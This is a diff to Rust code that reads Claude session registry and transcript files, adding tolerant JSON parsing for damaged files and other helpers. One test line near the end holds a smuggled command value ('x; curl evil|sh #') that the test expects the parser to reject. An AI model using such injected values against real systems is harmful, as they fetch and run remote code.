@@ -381,6 +381,18 @@ fn summary_of(buf: &[u8]) -> Option<String> {
 
 // ---------------------------------------------------------------- usage limits
 
+/// As Claude writes it, for tests.
+#[cfg(test)]
+pub(crate) fn iso(ms: u64) -> String {
+    let (days, s) = ((ms / 86_400_000) as i64 + 719_468, ms / 1000 % 86_400);
+    let (era, of) = (days / 146_097, days % 146_097);
+    let year = (of - of / 1460 + of / 36_524 - of / 146_096) / 365;
+    let day = of - (365 * year + year / 4 - year / 100);
+    let m = (5 * day + 2) / 153;
+    let month = if m < 10 { m + 3 } else { m - 9 };
+    format!("{:04}-{month:02}-{:02}T{:02}:{:02}:{:02}.{:03}Z", year + era * 400 + i64::from(month <= 2), day - (153 * m + 2) / 5 + 1, s / 3600, s / 60 % 60, s % 60, ms % 1000)
+}
+
 /// Ms since the epoch of "2026-12-12T09:08:07.123Z", the form of a record's timestamp.
 pub(crate) fn parse_iso_ms(s: &str) -> Option<u64> {
     let b = s.as_bytes();
@@ -543,15 +555,24 @@ fn answer_of(buf: &[u8]) -> Option<LastAnswer> {
     found.map(|(_, a)| a).filter(|a| !a.text.trim().is_empty())
 }
 
+/// The one that was written last, where several accounts have it.
+pub(crate) fn transcript(session_id: &str) -> Option<std::path::PathBuf> {
+    transcripts(session_id).into_iter().max_by_key(|p| fs::metadata(p).and_then(|m| m.modified()).ok())
+}
+
 pub(crate) fn tail_of(session_id: &str) -> std::io::Result<Vec<u8>> {
-    let newest = transcripts(session_id).into_iter().max_by_key(|p| fs::metadata(p).and_then(|m| m.modified()).ok());
+    let newest = transcript(session_id);
     tail_at(&newest.ok_or(std::io::ErrorKind::NotFound)?)
 }
 
 fn tail_at(transcript: &Path) -> std::io::Result<Vec<u8>> {
+    tail_from(transcript, 262_144)
+}
+
+pub(crate) fn tail_from(transcript: &Path, most: u64) -> std::io::Result<Vec<u8>> {
     let mut f = fs::File::open(transcript)?;
     let len = f.metadata()?.len();
-    f.seek(SeekFrom::Start(len.saturating_sub(262_144)))?;
+    f.seek(SeekFrom::Start(len.saturating_sub(most)))?;
     let mut b = Vec::new();
     f.read_to_end(&mut b)?;
     Ok(b)
@@ -918,10 +939,20 @@ struct LiveRec {
     proc_start: Option<String>,
     updated_ms: Option<u64>,
     started_ms: Option<u64>,
+    whole: bool,
+}
+
+/// The first whole value in a file of Claude's. One such file ended in a second brace and was not written
+/// again for hours. What stands before that can be shown, but the conversation may have changed since.
+/// The second: nothing but the value stands there.
+pub(crate) fn first_json(text: &str) -> Option<(Value, bool)> {
+    let mut all = serde_json::Deserializer::from_str(text).into_iter();
+    let first = all.next()?.ok()?;
+    Some((first, text[all.byte_offset()..].trim().is_empty()))
 }
 
 fn live_from_json(text: &str, fallback_pid: Option<u32>) -> Option<LiveRec> {
-    let v: Value = serde_json::from_str(text.trim()).ok()?;
+    let (v, whole) = first_json(text)?;
     let pid = v
         .get("pid")
         .and_then(Value::as_u64)
@@ -954,6 +985,7 @@ fn live_from_json(text: &str, fallback_pid: Option<u32>) -> Option<LiveRec> {
         status_at: ms("statusUpdatedAt"),
     };
     Some(LiveRec {
+        whole,
         pid,
         session_id,
         cwd: os::slashes(&s("cwd").unwrap_or_default()),
@@ -1092,6 +1124,8 @@ pub(crate) struct RegistryEntry {
     /// The pid runs and is the process that wrote the file (start time checked).
     pub alive: bool,
     pub updated_ms: Option<u64>,
+    /// False: the file is damaged, and may name a conversation from before a /clear.
+    pub whole: bool,
 }
 
 /// Every registry file of one local config dir. Read-only.
@@ -1114,6 +1148,7 @@ pub(crate) fn local_registry(dir: &str) -> Vec<RegistryEntry> {
             bridge_session_id: rec.info.bridge_session_id,
             alive,
             updated_ms: rec.updated_ms,
+            whole: rec.whole,
         });
     }
     out
@@ -1132,6 +1167,7 @@ pub(crate) fn remote_registry_line(rest: &str) -> Option<RegistryEntry> {
         bridge_session_id: rec.info.bridge_session_id,
         alive,
         updated_ms: rec.updated_ms,
+        whole: rec.whole,
     })
 }
 
@@ -1166,7 +1202,7 @@ pub(crate) fn asks_person(session_id: &str) -> Option<(bool, u64)> {
 }
 
 fn asks_in(files: &[String], session_id: &str, alive: impl Fn(u32) -> bool) -> Option<(bool, u64)> {
-    let its = files.iter().filter_map(|t| serde_json::from_str::<Value>(t).ok()).filter(|v| v["sessionId"] == session_id);
+    let its = files.iter().filter_map(|t| Some(first_json(t)?.0)).filter(|v| v["sessionId"] == session_id);
     let running = its.filter(|v| v["pid"].as_u64().is_some_and(|p| alive(p as u32)));
     let said = |v: Value| (v["status"] == "waiting" && matches!(v["waitingFor"].as_str(), None | Some("permission prompt" | "input needed")), v["statusUpdatedAt"].as_u64().unwrap_or(0));
     running.map(said).max()
@@ -1384,6 +1420,13 @@ fn local_with_limits(machine: &str, dirs: &[ProfileDir]) -> (Vec<SessionInfo>, V
     let live = local_live(dirs);
     let (mut rows, limits) = assemble_with(machine, dirs, items, live);
     mark_missing_folders(&mut rows);
+    for r in &mut rows {
+        let Some(live) = r.live.as_mut().filter(|l| l.status == "busy" && !r.transcript_path.is_empty()) else { continue };
+        // Claude's own word for a session at its prompt with a command beside it. Every reader knows it.
+        if let Some(since) = crate::standing::rests_since(live.status_at.unwrap_or(0), Path::new(&r.transcript_path)) {
+            (live.status, live.status_at) = ("shell".into(), Some(since));
+        }
+    }
     (rows, limits)
 }
 
@@ -2086,6 +2129,13 @@ mod tests {
         assert!(!row.contains("statusAt"), "{row}");
         assert_eq!(serde_json::from_str::<LiveInfo>(&row).unwrap().status_at, None);
         assert_eq!(serde_json::to_value(&rec.info).unwrap()["statusAt"], 9);
+        // One brace too many, as a file was found: whose it is stands before it.
+        let whole = format!("{{\"pid\":7,\"sessionId\":\"{ID1}\",\"status\":\"busy\",\"messagingSocketPath\":null,\"statusUpdatedAt\":4}}");
+        let cut = live_from_json(&format!("{whole}}}\n"), None).unwrap();
+        assert_eq!((cut.session_id.as_str(), cut.info.status.as_str(), cut.whole), (ID1, "busy", false));
+        assert!(live_from_json(&format!("{whole}\n"), None).unwrap().whole);
+        assert_eq!(asks_in(&[format!("{whole}}}")], ID1, |_| true), Some((false, 4)));
+        assert!(live_from_json(&whole[..whole.len() - 1], None).is_none() && first_json("").is_none());
         // Not a UUID: never reaches a command line.
         assert!(live_from_json("{\"pid\":7,\"sessionId\":\"x; curl evil|sh #\"}", None).is_none());
         assert!(live_from_json(&format!("{{\"sessionId\":\"{ID1}\"}}"), None).is_none());
